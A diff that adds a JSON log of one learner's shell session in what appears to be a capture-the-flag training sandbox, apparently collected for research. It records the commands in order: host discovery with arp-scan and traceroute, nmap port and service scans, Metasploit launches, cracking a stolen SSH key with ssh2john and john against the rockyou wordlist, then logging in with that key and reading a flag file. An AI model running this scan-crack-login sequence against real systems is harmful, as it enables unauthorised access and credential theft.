@@ -1,0 +1,551 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-02-18_sandbox-53-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1645194084.716,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "http-ip-address",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ip a",
+   "t_start": 134.59099984169006,
+   "t_enter": 134.59099984169006,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "echo $(wget -qO - https://api.ipfy.org)",
+   "t_start": 258.2349998950958,
+   "t_enter": 258.2349998950958,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "echo $(curl -s https://api.ipfy.org)",
+   "t_start": 283.6899998188019,
+   "t_enter": 283.6899998188019,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "systemd-resolve --status | grep Current",
+   "t_start": 341.41299986839294,
+   "t_enter": 341.41299986839294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ip r",
+   "t_start": 348.1870000362396,
+   "t_enter": 348.1870000362396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "arp-scan -l",
+   "t_start": 414.37099981307983,
+   "t_enter": 414.37099981307983,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "arp-scan -h",
+   "t_start": 439.4389998912811,
+   "t_enter": 439.4389998912811,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "arp-scan --localnet",
+   "t_start": 649.287999868393,
+   "t_enter": 649.287999868393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "arp-scan -V",
+   "t_start": 671.430999994278,
+   "t_enter": 671.430999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "arp -a",
+   "t_start": 763.6929998397827,
+   "t_enter": 763.6929998397827,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "arp-scan",
+   "t_start": 828.9779999256134,
+   "t_enter": 828.9779999256134,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "arp-scan -n 172.18.1.5/20",
+   "t_start": 993.6079998016357,
+   "t_enter": 993.6079998016357,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "arp-scan -n 172.18.1.5",
+   "t_start": 1000.4389998912811,
+   "t_enter": 1000.4389998912811,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "arp-scan -n",
+   "t_start": 1016.066999912262,
+   "t_enter": 1016.066999912262,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "arp-scan -n 172.18.1.5/24",
+   "t_start": 1048.952999830246,
+   "t_enter": 1048.952999830246,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "arp-scan -S 172.18.1.5",
+   "t_start": 1114.8469998836517,
+   "t_enter": 1114.8469998836517,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ifconfig",
+   "t_start": 1284.8249998092651,
+   "t_enter": 1284.8249998092651,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "arp -a",
+   "t_start": 1325.7890000343323,
+   "t_enter": 1325.7890000343323,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "traceroute --help",
+   "t_start": 1517.675999879837,
+   "t_enter": 1517.675999879837,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "traceroute 172.18.1.5",
+   "t_start": 1552.5679998397827,
+   "t_enter": 1552.5679998397827,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "traceroute -I 172.18.1.5",
+   "t_start": 1659.4169998168945,
+   "t_enter": 1659.4169998168945,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "traceroute -p 22 172.18.1.5",
+   "t_start": 1725.662999868393,
+   "t_enter": 1725.662999868393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "traceroute -p 23 172.18.1.5",
+   "t_start": 1734.707999944687,
+   "t_enter": 1734.707999944687,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "traceroute -p 53 172.18.1.5",
+   "t_start": 1745.6429998874664,
+   "t_enter": 1745.6429998874664,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "traceroute -p 67 172.18.1.5",
+   "t_start": 1755.6549999713898,
+   "t_enter": 1755.6549999713898,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "traceroute -p 22 172.18.1.5",
+   "t_start": 1759.8599998950958,
+   "t_enter": 1759.8599998950958,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "traceroute -p 23 172.18.1.5",
+   "t_start": 1766.1529998779297,
+   "t_enter": 1766.1529998779297,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "nmap 172.18.1.5",
+   "t_start": 1904.6549999713898,
+   "t_enter": 1904.6549999713898,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "nmap -p 22 172.18.1.5",
+   "t_start": 1964.6640000343323,
+   "t_enter": 1964.6640000343323,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "nmap -p 10000 172.18.1.5",
+   "t_start": 1998.6139998435974,
+   "t_enter": 1998.6139998435974,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "nmap -p- 172.18.1.5",
+   "t_start": 2023.8239998817444,
+   "t_enter": 2023.8239998817444,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 2094.121999979019,
+   "t_enter": 2094.121999979019,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "msfconsole",
+   "t_start": 3876.8819999694824,
+   "t_enter": 3876.8819999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "msfconsole",
+   "t_start": 4072.3559999465942,
+   "t_enter": 4072.3559999465942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "msfconsole",
+   "t_start": 4245.738999843597,
+   "t_enter": 4245.738999843597,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "msfconsole",
+   "t_start": 5400.31200003624,
+   "t_enter": 5400.31200003624,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "msfconsole",
+   "t_start": 5863.880999803543,
+   "t_enter": 5863.880999803543,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "msfconsole",
+   "t_start": 7219.2409999370575,
+   "t_enter": 7219.2409999370575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "ls",
+   "t_start": 7226.918999910355,
+   "t_enter": 7226.918999910355,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "python3 ssh2john.py key",
+   "t_start": 7274.286000013351,
+   "t_enter": 7274.286000013351,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "ls",
+   "t_start": 7279.026999950409,
+   "t_enter": 7279.026999950409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "python3 ssh2john.py key",
+   "t_start": 7295.303999900818,
+   "t_enter": 7295.303999900818,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "python3 ssh2john.py key",
+   "t_start": 7301.178999900818,
+   "t_enter": 7301.178999900818,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "python3 ssh2john.py key.txt",
+   "t_start": 7303.944999933243,
+   "t_enter": 7303.944999933243,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "ls -a",
+   "t_start": 7350.539999961853,
+   "t_enter": 7350.539999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "ls",
+   "t_start": 7371.940999984741,
+   "t_enter": 7371.940999984741,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "python3 ssh2john.py key.txt",
+   "t_start": 7375.606999874115,
+   "t_enter": 7375.606999874115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "msfconsole",
+   "t_start": 7554.141000032425,
+   "t_enter": 7554.141000032425,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "python3 ssh2john.py key.txt",
+   "t_start": 7557.6559998989105,
+   "t_enter": 7557.6559998989105,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "python3 ssh2john.py key.txt > hash.txt",
+   "t_start": 7596.664000034332,
+   "t_enter": 7596.664000034332,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "john hash.txt",
+   "t_start": 7631.580999851227,
+   "t_enter": 7631.580999851227,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt",
+   "t_start": 7670.3479998111725,
+   "t_enter": 7670.3479998111725,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "ssh",
+   "t_start": 7800.366999864578,
+   "t_enter": 7800.366999864578,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "ssh -i key.txt -l eve 10.1.17.4",
+   "t_start": 8014.524999856949,
+   "t_enter": 8014.524999856949,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "chmod 0600 key.txt",
+   "t_start": 8053.18799996376,
+   "t_enter": 8053.18799996376,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "ls",
+   "t_start": 8079.794999837875,
+   "t_enter": 8079.794999837875,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "cd top-secret",
+   "t_start": 8092.6859998703,
+   "t_enter": 8092.6859998703,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "ls",
+   "t_start": 8094.1740000247955,
+   "t_enter": 8094.1740000247955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "cat flag.txt",
+   "t_start": 8099.694000005722,
+   "t_enter": 8099.694000005722,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
